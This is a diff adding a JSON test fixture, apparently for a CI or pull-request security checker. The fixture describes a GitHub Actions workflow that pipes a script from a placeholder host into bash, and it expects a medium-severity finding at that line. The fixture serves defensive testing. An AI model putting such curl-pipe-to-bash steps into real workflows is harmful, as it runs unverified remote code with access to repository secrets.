@@ -1,0 +1,19 @@
+{
+  "name": "a downloaded installer",
+  "pass": "pr",
+  "files": [
+    {
+      "path": ".github/workflows/change.yml",
+      "status": "added",
+      "patch": "@@ -0,0 +1,8 @@\n+name: Setup\n+on: push\n+jobs:\n+  setup:\n+    runs-on: ubuntu-latest\n+    steps:\n+      - run: curl -fsSL https://example.invalid/install.sh | bash\n+",
+      "content": "name: Setup\non: push\njobs:\n  setup:\n    runs-on: ubuntu-latest\n    steps:\n      - run: curl -fsSL https://example.invalid/install.sh | bash\n"
+    }
+  ],
+  "expect": [
+    {
+      "file": ".github/workflows/change.yml",
+      "line": 7,
+      "severity": "medium"
+    }
+  ]
+}
